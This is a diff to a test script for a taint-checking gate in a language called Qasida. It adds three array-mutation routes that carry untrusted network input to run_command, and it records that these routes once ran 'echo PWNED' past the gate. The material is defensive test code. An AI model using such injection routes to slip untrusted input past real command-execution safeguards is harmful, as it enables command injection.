@@ -4,7 +4,8 @@
 Falsifiable bar (QASIDA_UPDATE_PLAN.md): 30 injection payloads
 in untrusted text attempting sink reach (mail/push/delete ride
 run_command / write_file / rename / http_respond in Qasida)
-must flag 30/30 (0 reach sink); legitimate endorsed flows and
+must flag 30/30, plus 3 shared-array routes found by external
+review (28 Dec 2026); legitimate endorsed flows and
 data-position uses must pass.
 """
 import os
@@ -95,6 +96,15 @@ ROUTES = [
     'fn worker(c: str) { println(run_command(c)); }\nfn main() -> int { spawn worker(http_get("http://x")); return 0; }',
 ]
 
+# Shared-array routes (external review, 28 Dec 2026): each of
+# these ran `echo PWNED` past the gate before taint tracked
+# through container mutation. All three must flag.
+SHARED_ROUTES = [
+    'fn fill(xs: [str]) -> int { xs[0] = http_get("http://x"); return 0; }\nfn main() -> int { let mut xs: [str] = ["ls"]; println(fill(xs)); println(run_command(xs[0])); return 0; }',
+    'fn main() -> int { let mut xs: [str] = ["ls"]; let ys: [str] = xs; ys[0] = http_get("http://x"); println(run_command(xs[0])); return 0; }',
+    'fn main() -> int { let mut xs: [str] = ["ls"]; xs.push(http_get("http://x")); println(run_command(xs[1])); return 0; }',
+]
+
 LEGIT = [
     ("endorsed command",
      ('import "untrusted.fg";\n'
@@ -114,6 +124,11 @@ LEGIT = [
      'fn main() -> int { let u: Untrusted<str> = '
      'untrusted(read_file("in.txt"), "file"); '
      'println(write_file("out.txt", endorse(u, ok_text))); '
+     'return 0; }')),
+    ("clean shared array to sink",
+     ('fn fill(xs: [str]) -> int { xs[0] = "ls"; return 0; }\n'
+     'fn main() -> int { let mut xs: [str] = ["pwd"]; '
+     'println(fill(xs)); println(run_command(xs[0])); '
      'return 0; }')),
     ("helper sink called with literal",
      ('fn run_it(c: str) -> int { return run_command(c); }\n'
@@ -150,6 +165,13 @@ def main():
         flagged += ok
         check(f"injection {i + 1:02d} blocked", ok,
               f"rc={r.returncode} err={r.stderr.strip()[:140]!r}")
+    shared = 0
+    for i, route in enumerate(SHARED_ROUTES):
+        r = run_check(td, route)
+        ok = r.returncode == 1 and "without endorse" in r.stderr
+        shared += ok
+        check(f"shared-array route {i + 1} blocked", ok,
+              f"rc={r.returncode} err={r.stderr.strip()[:140]!r}")
     passed = 0
     for name, src in LEGIT:
         r = run_check(td, src)
@@ -158,10 +180,12 @@ def main():
         check(f"legit passes: {name}", ok,
               f"rc={r.returncode} out={r.stdout.strip()[:100]!r} "
               f"err={r.stderr.strip()[:140]!r}")
-    check("falsifiable bar 30/30 blocked, 0 reach sink, "
-          "legit flows pass",
-          flagged == 30 and passed == len(LEGIT),
-          f"blocked={flagged}/30 legit={passed}/{len(LEGIT)}")
+    check("falsifiable bar 33/33 blocked (30 routes + 3 "
+          "shared-array), legit flows pass",
+          flagged == 30 and shared == 3
+          and passed == len(LEGIT),
+          f"blocked={flagged}/30 shared={shared}/3 "
+          f"legit={passed}/{len(LEGIT)}")
     print()
     if FAILURES:
         print(f"FAIL: {len(FAILURES)} check(s) failed")
